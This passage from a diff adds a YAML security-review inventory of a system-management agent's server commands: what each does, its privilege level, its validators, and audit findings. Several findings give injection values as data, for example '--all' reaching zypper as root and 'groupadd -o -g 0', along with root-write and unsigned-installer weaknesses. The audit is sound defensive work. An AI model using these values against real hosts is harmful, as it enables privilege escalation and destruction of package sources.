+    review_notes: []
+  cloud_backup_enable:
+    can_do: 'On a storage host: download and install the pinned icloudpd (binary or venv from
+      a pinned wheel), rclone, vdirsyncer and pyicloud into the agent''s state dir, and create
+      <storage path>/cloud-photos (a ZFS child dataset or directory) owned by the agent account.'
+    runs_as: agent user for downloads/pip; `zfs create <parent>/cloud-photos` via sudo (nsenter
+      in host namespace under systemd); directory made/owned via sysmanage-agent-helper op
+      cloud_account_file, else sudo mkdir/chown/chmod; root on Alpine/OpenBSD; not offered
+      on macOS/Windows
+    validates:
+    - src/sysmanage_agent/cloud_backup/layout.py:run_id
+    - src/sysmanage_agent/cloud_backup/layout.py:storage_path
+    - src/sysmanage_agent/cloud_backup/tool.py:checked
+    - installer/common/agent-helper-backup:op_cloud_account_file
+    deliberate_rce: false
+    review_notes:
+    - severity: low
+      where: src/sysmanage_agent/cloud_backup/kind_tools.py:install_venv
+      note: The top wheel is SHA-256 pinned, but its dependencies are pinned by version only
+        (--constraint pins file, no --require-hashes) and fetched from PyPI; on the BSDs cryptography/cffi/pydantic-core
+        are built from source. Runs as the agent user, not root.
+  cloud_backup_remove:
+    can_do: Delete one account's session directory (<state>/cloud_backup/sessions/icloud-<hex>)
+      with shutil.rmtree; photos are kept.
+    runs_as: agent user (its own state dir); root on Alpine/OpenBSD
+    validates:
+    - src/sysmanage_agent/cloud_backup/layout.py:session_dir
+    - src/sysmanage_agent/cloud_backup/layout.py:dir_name
+    deliberate_rce: false
+    review_notes: []
+  cloud_backup_run:
+    can_do: Run icloudpd for one Apple ID (connect, download, reconcile, list libraries),
+      writing photos into <storage path>/cloud-photos/icloud-<hex> and session cookies into
+      the agent's state dir; fetches the Apple password and 2FA code from the server over
+      HTTPS.
+    runs_as: agent user (icloudpd runs unprivileged); account directory created via sudo zfs
+      create / helper op cloud_account_file as for cloud_backup_enable; root on Alpine/OpenBSD
+    validates:
+    - src/sysmanage_agent/cloud_backup/layout.py:account_job
+    - src/sysmanage_agent/cloud_backup/layout.py:argv
+    - src/sysmanage_agent/cloud_backup/operations.py:CloudBackupOperations._code
+    deliberate_rce: false
+    review_notes:
+    - severity: low
+      where: src/sysmanage_agent/cloud_backup/layout.py:apple_id
+      note: The Apple ID regex allows a leading '-'; it is always passed as the value of --username
+        so it is not parsed as an option, but there is no explicit guard.
+    - severity: low
+      where: src/sysmanage_agent/cloud_backup/runner.py:run
+      note: icloudpd runs with --log-level debug; only INFO+ lines are kept and the password
+        is scrubbed, but there is no overall run timeout beyond the 15-minute 2FA wait.
+  cloud_dav_run:
+    can_do: Run vdirsyncer (discover/sync) for iCloud Contacts or Calendars into the account's
+      directory, with a fixed iCloud URL and the app-specific password given at its prompt.
+    runs_as: agent user; account directory as for cloud_backup_run; root on Alpine/OpenBSD
+    validates:
+    - src/sysmanage_agent/cloud_backup/kind_layout.py:kind_job
+    - src/sysmanage_agent/cloud_backup/kind_layout.py:vdirsyncer_config
+    deliberate_rce: false
+    review_notes: []
+  cloud_drive_run:
+    can_do: Run rclone to sign in to (connect) or copy (download) one account's iCloud Drive
+      into the account's directory on the storage path; secrets (Apple password, config key,
+      2FA code) fetched from the server and typed on rclone's stdin.
+    runs_as: agent user; account directory as for cloud_backup_run (sudo zfs create / helper
+      cloud_account_file); root on Alpine/OpenBSD
+    validates:
+    - src/sysmanage_agent/cloud_backup/kind_layout.py:kind_job
+    - src/sysmanage_agent/cloud_backup/kind_layout.py:refuse_deleting
+    - src/sysmanage_agent/cloud_backup/layout.py:storage_path
+    deliberate_rce: false
+    review_notes: []
+  cloud_notes_export:
+    can_do: 'On a Mac: find the local user whose iCloud account is the given Apple ID, copy
+      that user''s Notes database and export all notes and attachments to /Library/Application
+      Support/SysManage/Notes/icloud-<hex>; installs the pinned apple-notes-parser venv on
+      first use.'
+    runs_as: root (macOS agent runs as root; needs Full Disk Access granted to the agent's
+      python)
+    validates:
+    - src/sysmanage_agent/cloud_backup/notes.py:notes_job
+    - src/sysmanage_agent/cloud_backup/notes.py:find_user
+    deliberate_rce: false
+    review_notes:
+    - severity: medium
+      where: src/sysmanage_agent/cloud_backup/notes.py:find_user
+      note: '28.3: privacy-sensitive by design (consent model), not built. Was: Any local user''s
+        Notes are exported by root on the server''s request, matched only by the Apple ID the server
+        names; there is no consent from that user and the export then flows into the Mac''s own
+        backups. Privacy-sensitive by design.'
+  cloud_notes_run:
+    can_do: Run the pinned pyicloud helper (read-only) to download one account's iCloud Notes
+      into the account's directory; password passed on the helper's stdin.
+    runs_as: agent user; account directory as for cloud_backup_run; root on Alpine/OpenBSD
+    validates:
+    - src/sysmanage_agent/cloud_backup/kind_layout.py:kind_job
+    deliberate_rce: false
+    review_notes: []
+  collect_available_packages:
+    can_do: Runs the host's package managers' read-only listing and sends the available-package
+      catalog (or a delta) to the server; parameters.known_fingerprint only lets it skip the
+      send.
+    runs_as: agent user; root on Alpine/OpenBSD/macOS (Homebrew listing dropped to the brew
+      owner via sudo -u); SYSTEM on Windows
+    validates: nothing
+    deliberate_rce: false
+    review_notes: []
+  collect_certificates:
+    can_do: Reads certificate files (and macOS keychains) and sends certificate metadata to
+      the server.
+    runs_as: agent user (unprivileged read; some cert dirs not readable); root on Alpine/OpenBSD/macOS;
+      SYSTEM on Windows
+    validates: nothing
+    deliberate_rce: false
+    review_notes: []
+  collect_compliance_evidence:
+    can_do: Collects compliance evidence (sshd -T, auditctl -l, auditd/aide config, login.defs,
+      PAM, modprobe, chrony, service states) and sends it to the server; takes no parameters.
+    runs_as: agent user; root via sudo rules for 'sshd -T', 'auditctl -l', 'cat /etc/audit/auditd.conf',
+      'cat /etc/aide.conf'; root on Alpine/OpenBSD/macOS; SYSTEM on Windows.
+    validates: nothing
+    deliberate_rce: false
+    review_notes: []
+  collect_diagnostics:
+    can_do: Runs a fixed set of shell commands per requested section (journalctl/syslog tails,
+      dmesg, auth log, ps, ip/ifconfig, netstat/ss, df, filtered env, sshd_config, network
+      config) and reads ./config.yaml and logs/agent.log, sends all of it to the server; also
+      triggers a backup storage re-audit.
+    runs_as: agent user via create_subprocess_shell with fixed strings (not elevated); root
+      on Alpine/OpenBSD/macOS; SYSTEM on Windows
+    validates:
+    - src/sysmanage_agent/diagnostics/diagnostic_collector.py:DiagnosticCollector._collect_single_diagnostic_type
+      (collection_types matched against fixed names; unknown ignored)
+    deliberate_rce: false
+    review_notes:
+    - severity: low
+      where: src/sysmanage_agent/diagnostics/diagnostic_collector.py:DiagnosticCollector._collect_agent_logs
+      note: 'FIXED 2026-12-17: diagnostic_collector.py:_collect_agent_logs/_collect_error_logs
+        (log_redaction.redact_text over the tail of the agent''s real log file) and _send_diagnostic_result
+        (log_redaction.redact over the whole bundle, every section). Was: ships the last 100
+        lines of logs/agent.log (and ERROR lines) unredacted; handle_command logged every
+        command''s full parameters at INFO, so armored GPG keys, deployed file contents, script
+        bodies and tokens were exfiltrated via diagnostics.'
+    - severity: low
+      where: src/sysmanage_agent/diagnostics/diagnostic_collector.py:DiagnosticCollector._collect_configuration_files
+      note: 'FIXED 2026-12-17: diagnostic_collector.py:_collect_configuration_files reads the
+        config file the agent loaded (diagnostic_redaction.agent_config_path) and sends it through
+        diagnostic_redaction.redacted_config (secret-named keys replaced); sshd_config and auth
+        logs go through the bundle-wide redaction. Was: config.yaml (relative to cwd) and sshd_config
+        sent verbatim, so the auto-approve / enrollment tokens went to the server.'
+    - severity: low
+      where: src/sysmanage_agent/diagnostics/diagnostic_collector.py:DiagnosticCollector._collect_all_diagnostic_types
+      note: 'FIXED 2026-12-17: diagnostic_redaction.py:requested_types (known names only, each
+        once). Was: collection_types is an unbounded list and duplicates are not removed, so one command
+        can repeat every shell-command section any number of times.'
+  collect_processes:
+    can_do: Enumerates processes with psutil (name, user, command line up to 4096 chars) and
+      sends them to the server.
+    runs_as: agent user; root on Alpine/OpenBSD/macOS; SYSTEM on Windows
+    validates: nothing
+    deliberate_rce: false
+    review_notes: []
+  collect_roles:
+    can_do: Detects server roles (installed packages, service status) and sends them to the
+      server.
+    runs_as: agent user; root on Alpine/OpenBSD/macOS (some queries dropped to SUDO_USER via
+      sudo -u); SYSTEM on Windows
+    validates: nothing
+    deliberate_rce: false
+    review_notes: []
+  configure_network_discovery:
+    can_do: Turns passive LAN listening (ARP/ND raw capture, mDNS, SSDP, optional reverse
+      DNS) on or off, sets the report interval, and persists the choice to ~/.sysmanage-agent/network_discovery.json
+      so it survives restarts.
+    runs_as: agent user, in-process (no subprocess); Linux raw capture needs CAP_NET_RAW from
+      the systemd unit (AF_PACKET); FreeBSD/NetBSD unprivileged agent falls back to multicast
+      sockets only; root (BPF) on OpenBSD/macOS; SYSTEM on Windows (multicast only).
+    validates:
+    - src/sysmanage_agent/operations/network_discovery_operations.py:_clamp_interval
+    - src/sysmanage_agent/operations/network_discovery_operations.py:NetworkDiscoveryOperations.configure_network_discovery
+    deliberate_rce: false
+    review_notes: []
+  create_child_host:
+    can_do: 'Nothing: stub returns feature_not_licensed; parameters ignored. Real child host
+      work goes through apply_deployment_plan (Pro+ engine plans).'
+    runs_as: agent process only (no subprocess, no elevation) on every platform
+    validates: nothing
+    deliberate_rce: false
+    review_notes:
+    - severity: low
+      where: src/sysmanage_agent/communication/message_handler.py:MessageHandler._handle_command_message
+      note: Even though the handler is a stub, the receive path still special-cases create_child_host
+        and logs server-supplied vm_name/hostname/child_host_id unescaped at INFO (message_logging_helpers.log_child_host_received).
+        Dead diagnostic code tied to a command that can no longer do anything; newline-bearing
+        values can forge log lines.
+  create_host_group:
+    can_do: 'Creates a local group with an optional gid (Windows: optional comment).'
+    runs_as: 'Linux: root via sudo rule ''groupadd *'' (busybox addgroup on Alpine, root);
+      FreeBSD: sudo ''pw groupadd *''; OpenBSD root groupadd; NetBSD has no sudo rule (fails
+      unprivileged); macOS root dscl; Windows SYSTEM ''net localgroup ... /add''.'
+    validates: nothing
+    deliberate_rce: false
+    review_notes:
+    - severity: low
+      where: src/sysmanage_agent/operations/user_account_operations.py:UserAccountOperations._create_linux_group
+      note: group_name and gid are not validated and there is no '--', so a leading '-' reaches
+        groupadd/pw/dscl/net as an option. On macOS an existing group record (e.g. 'admin')
+        is overwritten by 'dscl . create /Groups/<name> PrimaryGroupID <gid>'. The sudo rule
+        'groupadd *' lets the agent user pass any options (e.g. -o -g 0).
+  create_host_user:
+    can_do: Creates a local user account with optional uid, primary group, home directory,
+      shell, full name and (Windows) password and flags.
+    runs_as: 'Linux/FreeBSD/NetBSD with helper: root via sysmanage-agent-helper op user_add
+      (signed create_host_user, validated); without helper: useradd / busybox adduser as root
+      (Alpine, root agents); OpenBSD root useradd; macOS root dscl + createhomedir; Windows
+      SYSTEM ''net user ... /add'' and PowerShell Set-LocalUser.'
+    validates:
+    - installer/common/agent-helper-ops:op_user_add
+    - installer/common/agent-helper-ops:user_options
+    - src/sysmanage_agent/operations/user_account_operations.py:_ps_literal
+    deliberate_rce: false
+    review_notes:
+    - severity: low
+      where: src/sysmanage_agent/operations/user_account_operations.py:UserAccountOperations._create_macos_user
+      note: 'FIXED 2026-12-17: operations/account_validation.py:check_new_user (POSIX name, so no
+        ''/'' or ''..''; uid never 0 and at least 500 on macOS),
+        UserAccountOperations._free_macos_id (an existing name or id is refused, never rewritten)
+        and the gid-0 primary group refusal; account_protection.check_direct_user now also checks
+        shell and home on macOS.'
+    - severity: low
+      where: src/sysmanage_agent/operations/user_account_operations.py:UserAccountOperations._create_linux_user
+      note: 'FIXED 2026-12-17: UserAccountOperations._new_user_refusal on every path:
+        account_validation (name grammar, no leading ''-'', uid 0, gid-0 group, full name) and
+        account_protection.check_primary_group (root, wheel, sudo, admin, adm, shadow, disk, kmem,
+        operator, docker, lxd, sysmanage-agent, by name or by gid); without the helper also
+        account_protection.check_direct_user (shell from /etc/shells or nologin, home under /home,
+        /usr/home, /var/home, /export/home, macOS /Users). Tests: tests/test_account_protection.py.'
+    - severity: low
+      where: src/sysmanage_agent/operations/user_account_operations.py:UserAccountOperations._create_windows_user
+      note: 'FIXED 2026-12-17: user_account_operations.py:_create_windows_user creates the
+        account with PowerShell New-LocalUser (+ Add-LocalGroupMember Users, as net user /add
+        did) and reads the password base64-encoded from stdin (_run_command stdin_data), so
+        it is on no command line; agent_utils.py:MessageProcessor.handle_command logs parameter
+        names only (utils/log_redaction.py); names are checked by account_validation.check_new_user.
+        Was: password on the ''net user'' command line and in the INFO parameter log; username
+        unvalidated, ''/'' prefix read by net.exe as a switch.'
+    - severity: low
+      where: installer/common/agent-helper-ops:_group
+      note: 'FIXED 2026-12-17: installer/common/agent-helper-ops:_group refuses gid 0 and the
+        administrative groups (PRIVILEGED_GROUPS, by name or the gid''s name); USER and GROUP end in
+        \Z, not $ (agent account_validation too). Tests: tests/test_agent_helper_host_ops.py.'
+  delete_child_host:
+    can_do: 'Nothing: stub returns feature_not_licensed; parameters ignored. Real child host
+      work goes through apply_deployment_plan (Pro+ engine plans).'
+    runs_as: agent process only (no subprocess, no elevation) on every platform
+    validates: nothing
+    deliberate_rce: false
+    review_notes: []
+  delete_host_group:
+    can_do: Deletes any named local group.
+    runs_as: 'Linux: root via sudo rule ''groupdel *'' (busybox delgroup on Alpine, root);
+      FreeBSD sudo ''pw groupdel *''; OpenBSD root; NetBSD no sudo rule; macOS root dscl;
+      Windows SYSTEM ''net localgroup ... /delete''.'
+    validates: nothing
+    deliberate_rce: false
+    review_notes:
+    - severity: low
+      where: src/sysmanage_agent/operations/user_account_operations.py:UserAccountOperations._delete_linux_group
+      note: 'FIXED 2026-12-17: operations/account_protection.py:check_delete_group: never root,
+        wheel, sudo, admin, adm, shadow, disk, kmem, operator, docker, lxd, sysmanage-agent, the
+        agent''s own group or a gid below 1000 (500 on macOS); on Windows never a built-in group
+        (Administrators, Users, Remote Desktop Users ...). A leading ''-'' was already refused by
+        account_validation.check_name.'
+  delete_host_user:
+    can_do: Deletes any named local user account and, by default, the group of the same name.
+    runs_as: 'Linux: root via sudo rule ''userdel *'' and ''groupdel *'' (busybox deluser
+      on Alpine, root); FreeBSD: sudo ''pw userdel *'' / ''pw groupdel *''; OpenBSD root;
+      NetBSD no sudo rule; macOS root ''dscl . delete''; Windows SYSTEM ''net user ... /delete''.'
+    validates: nothing
+    deliberate_rce: false
+    review_notes:
+    - severity: low
+      where: src/sysmanage_agent/operations/user_account_operations.py:UserAccountOperations._delete_linux_user
+      note: 'FIXED 2026-12-17: operations/account_protection.py:check_delete_user (from
+        UserAccountOperations.delete_host_user): never root, toor, nobody, nfsnobody,
+        sysmanage-agent, the agent''s own account, a uid below 1000 (500 on macOS) or 65534/65535;
+        on Windows never a built-in account (Administrator, Guest, DefaultAccount,
+        WDAGUtilityAccount, SYSTEM, krbtgt). A same-named protected group is kept. Names are
+        POSIX-checked first (account_validation.check_name), so the dscl record path is safe. The
+        sudo rule ''userdel *'' itself cannot be narrowed by sudoers (28.3).'
+  delete_third_party_repositories:
+    can_do: 'Removes each listed package source: deletes a server-named apt/yum repo file,
+      add-apt-repository --remove, dnf copr remove, zypper removerepo, edits apk/pacman/pkgin
+      files, deletes a FreeBSD repos/<name>.conf, brew untap, or choco/winget source remove.'
+    runs_as: 'Debian/RHEL file removal: root via sysmanage-agent-helper op repo_file_remove
+      (signed command, repo directories only); no helper: ''rm -f <path>'' as root on a root
+      agent; sudo add-apt-repository * / dnf * / zypper *; Arch/FreeBSD/NetBSD: helper repo_file_write/repo_file_remove;
+      Alpine root; macOS brew owner; Windows SYSTEM via cmd.exe.'
+    validates:
+    - src/sysmanage_agent/operations/bsd_repository_changes.py:_freebsd_path
+    - src/sysmanage_agent/operations/bsd_repository_changes.py:homebrew_untap
+    - src/sysmanage_agent/operations/windows_repository_operations.py:WindowsRepositoryOperations.change_windows_repository
+    - installer/common/agent-helper-files:op_repo_file_remove
+    - installer/common/agent-helper-ops:op_repo_file_write
+    deliberate_rce: false
+    review_notes:
+    - severity: low
+      where: src/sysmanage_agent/operations/linux_repository_operations.py:LinuxRepositoryOperations.delete_zypper_repository
+      note: 'FIXED 2026-12-17: linux_repository_operations.py:
+        delete/enable/disable_zypper_repository and enable/disable_yum_repository check
+        repository_input.repo_id_problem (first character a letter, digit or ''_'') and pass ''--''
+        before the name, so ''--all'' is refused. Naming an official repository stays possible on
+        purpose (the UI lists every repository). The repo name is quoted but can start with ''-'':
+        name=''--all'' gives ''zypper removerepo --all'' as root and removes every repository,
+        including the official update sources. The same applies to modifyrepo for enable/disable. No
+        ''--'' and no check that the name is a listed third-party repo.'
+    - severity: low
+      where: src/sysmanage_agent/operations/repository_files.py:remove_root_file
+      note: 'FIXED 2026-12-17: repository_files.py:repository_path_problem confines the root-agent
+        rm -f / install -m 0644 to the helper''s set (files directly in /etc/apt/sources.list.d,
+        /etc/yum.repos.d, /etc/zypp/repos.d, /usr/local/etc/pkg/repos by extension, or pacman.conf /
+        apk repositories / pkgin repositories.conf), normalized, never a symlink. Without the root
+        helper (a root-run Debian/RHEL agent), file_path from the server reaches ''rm -f <path>'' as
+        root with no directory confinement; the only check is os.path.exists. The helper path
+        confines it to repo directories under a signed command.'
+    - severity: low
+      where: src/sysmanage_agent/operations/repository_operations.py:ThirdPartyRepositoryOperations.delete_third_party_repositories
+      note: 'FIXED 2026-12-17: repository_operations.py:repository_entries: delete/enable/disable
+        take a list of at most 100 objects, else nothing runs. The repositories list is unbounded
+        and each entry runs one or more root commands; entries are assumed to be dicts (a non-dict
+        raises and aborts the remainder).'
+  deploy_files:
+    can_do: Writes server-supplied files (any path, content, mode up to 07777 incl. setuid,
+      owner uid/gid) atomically, optionally keeping <path>.sysmanage.bak and checking a SHA-256.
+    runs_as: agent user for paths the agent can write; root via sysmanage-agent-helper (op
+      plan_file, only for a file named in the server-signed deploy_files/apply_deployment_plan/execute_command_sequence)
+      on sudo-mode hosts; root on Alpine/OpenBSD/macOS; SYSTEM on Windows (a sudo host without
+      the helper falls back to 'sudo install', which sudoers no longer grants)
+    validates:
+    - src/sysmanage_agent/operations/generic_deployment.py:GenericDeployment._verify_pre_write_hash
+      (only when expected_sha256 is sent)
+    - src/sysmanage_agent/operations/generic_deployment.py:_parse_octal_mode / _mode_to_permissions
+      (mode clamped to 0..07777, else 0644)
+    - installer/common/agent-helper-plan:op_plan_file (signed command, check_path absolute+normalized,
+      DENY list + deny_prefixes, O_NOFOLLOW parent, 64 MiB cap, once per nonce)
+    deliberate_rce: false
+    review_notes:
+    - severity: high
+      where: src/sysmanage_agent/operations/generic_deployment.py:GenericDeployment._write_atomic
+      note: '28.3: what a root or SYSTEM agent may write (path confinement, per-file signature) is
+        the root-agent / signature model, not built. Was: On root agents (Alpine/OpenBSD/macOS) and
+        Windows the agent itself writes any path with any owner and any mode (setuid included),
+        creating parents with os.makedirs, with no path confinement, no deny list and no per-file
+        signature check (only the global command_guard, which obeys unsigned commands until command
+        keys exist). /etc/sudoers, cron, authorized_keys, launchd plists are all writable:
+        root-equivalent by construction. The helper''s deny list protects only the sudo-mode path.'
+    - severity: medium
+      where: installer/common/agent-helper-plan:op_plan_file
+      note: '28.3: an allow-list of deploy targets is a design decision, not built. Was: The
+        helper path is a deny list, not an allow list: a signed command may still write /etc/cron.d,
+        /etc/systemd/system, /root/.ssh/authorized_keys, /usr/bin or /etc/passwd as root with any
+        owner and a setuid mode (file_mode allows 07777).'
+    - severity: low
+      where: src/sysmanage_agent/operations/generic_deployment.py:GenericDeployment.deploy_files
+      note: 'FIXED 2026-12-17: generic_deployment.py:_files_refusal (a list of mappings, at
+        most MAX_DEPLOY_FILES=256 files and MAX_DEPLOY_BYTES=64 MiB of content in all, refused
+        whole before anything is written) and agent_utils.py:MessageProcessor.handle_command
+        (parameter names only). Was: unbounded file count and content size at the agent; file
+        contents logged at INFO by handle_command''s parameter log.'
+    - severity: low
+      where: src/sysmanage_agent/operations/generic_deployment.py:GenericDeployment._write_atomic
+      note: '28.3: Windows ACLs for deployed files need a design, not built. Was: On Windows
+        os.chown is skipped and POSIX mode bits are mostly meaningless, so a file the plan marks
+        0600 gets the parent directory''s inherited ACL (may be readable by Users).'
+  disable_bhyve:
+    can_do: 'Nothing: stub returns feature_not_licensed; parameters ignored. Real child host
+      work goes through apply_deployment_plan (Pro+ engine plans).'
+    runs_as: agent process only (no subprocess, no elevation) on every platform
+    validates: nothing
+    deliberate_rce: false
+    review_notes: []
+  disable_kvm_modules:
+    can_do: 'Nothing: stub returns feature_not_licensed; parameters ignored. Real child host
+      work goes through apply_deployment_plan (Pro+ engine plans).'
+    runs_as: agent process only (no subprocess, no elevation) on every platform
+    validates: nothing
+    deliberate_rce: false
+    review_notes: []
+  disable_third_party_repositories:
+    can_do: 'Disables each listed source: comments deb lines or adds ''Enabled: no'' in a
+      server-named apt file, dnf config-manager --set-disabled, zypper modifyrepo --disable,
+      apk/pacman/pkgin/FreeBSD file edits, or choco source disable.'
+    runs_as: 'Debian: root via sysmanage-agent-helper op repo_file_write (signed), or install
+      -m 0644 as root without the helper; RHEL: sudo dnf config-manager *; SUSE: sudo zypper
+      *; Arch/FreeBSD/NetBSD: helper; Alpine root; Windows SYSTEM via cmd.exe.'
+    validates:
+    - src/sysmanage_agent/operations/bsd_repository_changes.py:_freebsd_path
+    - src/sysmanage_agent/operations/windows_repository_operations.py:WindowsRepositoryOperations.change_windows_repository
+    - installer/common/agent-helper-ops:op_repo_file_write
+    - installer/common/agent-helper-ops:check_content
+    deliberate_rce: false
+    review_notes:
+    - severity: low
+      where: src/sysmanage_agent/operations/linux_repository_operations.py:LinuxRepositoryOperations.disable_zypper_repository
+      note: 'FIXED 2026-12-17: repo_id_problem (no leading ''-'') and ''--'' on zypper modifyrepo
+        and dnf config-manager --set-disabled. Whether disabling an official repository by name
+        should be refused is a 28.3 policy question (the UI lists all of them). name=''--all'' gives
+        ''zypper modifyrepo --disable --all'' as root, which disables every repository including
+        security updates. dnf config-manager --set-disabled has the same leading-''-'' gap. There is
+        no ''--'' and no allow-list of third-party repo names; the apk/pacman edits refuse official
+        sections, but the dnf and zypper paths have no such check.'
+  enable_kvm_modules:
+    can_do: 'Nothing: stub returns feature_not_licensed; parameters ignored. Real child host
+      work goes through apply_deployment_plan (Pro+ engine plans).'
+    runs_as: agent process only (no subprocess, no elevation) on every platform
+    validates: nothing
+    deliberate_rce: false
+    review_notes: []
+  enable_package_manager:
+    can_do: 'Install and enable an additional package manager from a fixed allow-list: flatpak
+      (plus the Flathub remote), snapd, Homebrew (signed Homebrew.pkg on macOS), Chocolatey
+      or Scoop (their install.ps1 downloaded and run).'
+    runs_as: agent user; root via sudo rules (apt/dnf/zypper/pacman install, flatpak remote-add
+      flathub, systemctl enable); Homebrew via installer -pkg as root on macOS; SYSTEM on
+      Windows (PowerShell -ExecutionPolicy Bypass -File)
+    validates:
+    - src/sysmanage_agent/operations/package_manager_operations.py:PackageManagerOperations.enable_package_manager
+      (fixed handler map)
+    - src/sysmanage_agent/operations/homebrew_install.py (pkgutil --check-signature team id)
+    deliberate_rce: false
+    review_notes:
+    - severity: medium
+      where: src/sysmanage_agent/operations/package_manager_operations.py:PackageManagerOperations._start_installer
+      note: '28.3: community.chocolatey.org/install.ps1 and get.scoop.sh are unversioned (always
+        the latest script), so no sha256 can be pinned; needs a signature policy (e.g. Authenticode
+        publisher check for Chocolatey). Chocolatey and Scoop installers are fetched from fixed
+        https URLs and run as SYSTEM with -ExecutionPolicy Bypass with no checksum or signature
+        check; trust rests entirely on TLS to community.chocolatey.org / get.scoop.sh.'
+  enable_third_party_repositories:
+    can_do: 'Enables each listed source: uncomments deb lines or drops ''Enabled: no'' in
+      a server-named apt file, dnf config-manager --set-enabled, zypper modifyrepo --enable,
+      apk/pacman/pkgin/FreeBSD file edits, or choco source enable.'
+    runs_as: 'Debian: root via sysmanage-agent-helper op repo_file_write (signed), or install
+      -m 0644 as root without the helper; RHEL: sudo dnf config-manager *; SUSE: sudo zypper
+      *; Arch/FreeBSD/NetBSD: helper; Alpine root; Windows SYSTEM via cmd.exe.'
+    validates:
+    - src/sysmanage_agent/operations/bsd_repository_changes.py:_freebsd_path
+    - src/sysmanage_agent/operations/windows_repository_operations.py:WindowsRepositoryOperations.change_windows_repository
+    - installer/common/agent-helper-ops:op_repo_file_write
+    - installer/common/agent-helper-ops:check_content
+    deliberate_rce: false
+    review_notes:
+    - severity: low
+      where: src/sysmanage_agent/operations/linux_repository_operations.py:LinuxRepositoryOperations.enable_yum_repository
+      note: 'FIXED 2026-12-17: enable_yum_repository / enable_zypper_repository check
+        repository_input.repo_id_problem and run dnf config-manager --set-enabled -- NAME / zypper
+        modifyrepo --enable -- NAME. repo_name is quoted but not checked for a leading ''-'', so a
+        name like ''--setopt=...'' or ''--save'' reaches ''dnf config-manager'' as root as an
+        option. There is no ''--'' and no check that the name is an existing repo id. zypper
+        modifyrepo --enable has the same gap (''--all'' re-enables every repository).'
+    - severity: low
+      where: src/sysmanage_agent/operations/linux_repository_operations.py:LinuxRepositoryOperations._toggle_apt_repository
+      note: 'FIXED 2026-12-17: without the helper, repository_files.write_root_file refuses any
+        path but a repository file (repository_path_problem); the helper path is signed. Those
+        directories are root-owned, so the read-then-write window is not reachable by the agent
+        account. file_path comes from the server. Without the helper (root-run agent)
+        write_root_file runs ''install -m 0644 <tmp> <file_path>'' as root on any path whose content
+        the toggle changes: any file with ''^# *deb '' lines, or any ''*.sources'' file. That also
+        forces mode 0644. The read and the check are done before the root write (TOCTOU).'
+  enable_wsl:
+    can_do: 'Nothing: stub returns feature_not_licensed; parameters ignored. Real child host
+      work goes through apply_deployment_plan (Pro+ engine plans).'
+    runs_as: agent process only (no subprocess, no elevation) on every platform
+    validates: nothing
+    deliberate_rce: false
+    review_notes: []
+  ensure_swap:
+    can_do: Create (or turn back on) SysManage's own swap file at /, /var, /home or /usr (or
+      a btrfs/ZFS equivalent) of a server-chosen size, and add it to /etc/fstab.
+    runs_as: agent user; root via exact sudo rules (dd ... of=<mount>/sysmanage.swap, mkswap,
+      swapon, btrfs filesystem mkswapfile); chmod and /etc/fstab edit via sysmanage-agent-helper
+      (ops swap_file_mode, swap_fstab); root on Alpine/OpenBSD/macOS
+    validates:
+    - src/sysmanage_agent/operations/swap_file.py:check_size
+    - src/sysmanage_agent/operations/swap_file.py:choose_mount
+    deliberate_rce: false
+    review_notes:
+    - severity: low
+      where: src/sysmanage_agent/operations/swap_file.py:ensure_swap
+      note: Only size_mb comes from the server and it is bounded to whole GB from 1024 to
+        8192; path and mount are chosen locally from a fixed candidate list, and the sudoers
+        rules name exact argv. Nothing notable.
+  equip_backup:
+    can_do: 'Install or upgrade restate (and restate-proxy) as root: adds the restate PPA
+      (add-apt-repository) or COPR, or downloads release packages from GitHub and installs
+      them with apt-get/dnf/zypper/apk/pkg/pkg_add/msiexec/installer, or brew; Amazon Linux
+      swaps gnupg2-minimal for gnupg2-full; may restart a running restate-proxy and add antivirus
+      exclusions.'
+    runs_as: agent user; package steps root via sudo rules (nsenter --mount=/proc/1/ns/mnt
+      -- add-apt-repository/apt-get, dnf, zypper, apk, pkg, pkgin, doas pkg_add); root on
+      Alpine/OpenBSD/macOS (brew run as Homebrew's owner via sudo -u); SYSTEM on Windows (msiexec)
+    validates:
+    - src/sysmanage_agent/core/agent_delegators.py:equip_backup
+    - src/sysmanage_agent/backup/equip_release.py:_download
+    deliberate_rce: false
+    review_notes:
+    - severity: medium
+      where: src/sysmanage_agent/backup/equip_release.py:_download
+      note: '28.3: SHA256SUMS come from the same GitHub release; real integrity needs a pinned
+        signing key for restate releases (signature model). Packages are checked only against
+        SHA256SUMS fetched from the same GitHub release (no pinned digest, no signature), then
+        installed as root with zypper --allow-unsigned-rpm, apk --allow-untrusted, pkg_add -D
+        unsigned, pkg add -f, msiexec. A compromised release or account means root on every host
+        that is equipped; the server cannot choose the URL (only booleans proxy/local/upgrade are
+        read).'
+    - severity: medium
+      where: src/sysmanage_agent/backup/equip.py:ubuntu_steps
+      note: '28.3: whether Equip may add the restate PPA / COPR as a permanent, root-trusted
+        package source is a trust decision. Ubuntu/Fedora add a third-party PPA / COPR as a
+        permanent package source, so that repository is trusted as root for all future apt/dnf
+        upgrades, not only for restate.'
+    - severity: low
+      where: src/sysmanage_agent/backup/equip_release.py:install
+      note: 'NOT A BUG: <state>/equip is created 0755 and owned by the agent account, so only that
+        account can replace the file, and it already holds apt-get * (narrowing that rule is 28.3).
+        The checksum is verified in memory by the agent, then the package is written to
+        <state>/equip (agent-owned, 0755) and root installs it by path: a TOCTOU between the
+        agent''s check and root''s install (moot while the sudo rule `apt-get *` already lets the
+        account install any local .deb).'
+  execute_command_sequence:
+    can_do: 'Runs a server-supplied list of steps in order: arbitrary shell command strings,
+      file deployments (deploy_files semantics) and wait_condition polls of a shell command
+      until its output contains a string; sends progress messages of a server-chosen type.'
+    runs_as: shell and wait_condition steps as the agent user via create_subprocess_shell
+      (not elevated; a step can call sudo -n for allowlisted tools); deploy_file steps as
+      deploy_files (helper op plan_file when signed); root on Alpine/OpenBSD/macOS; SYSTEM
+      on Windows
+    validates:
+    - installer/common/agent-helper-plan:op_plan_file (deploy_file steps on the helper path
+      only)
+    deliberate_rce: true
+    review_notes:
+    - severity: low
+      where: src/sysmanage_agent/operations/system_control.py:SystemControl.execute_shell_command
+      note: 'FIXED 2026-12-17: GenericDeployment._sequence_refusal refuses a sequence with any
+        shell or wait-condition step while script_execution.enabled is off
+        (script_approval.check_enabled), before any step runs. Not consulted:
+        script_approval.require_approval (a sequence carries no approval id; holding them would stop
+        child-host provisioning on such hosts): decision for Bryan.'
+    - severity: low
+      where: src/sysmanage_agent/operations/generic_deployment.py:GenericDeployment._execute_wait_condition_step
+      note: 'FIXED 2026-12-17: operations/sequence_bounds.py:steps_refusal (from
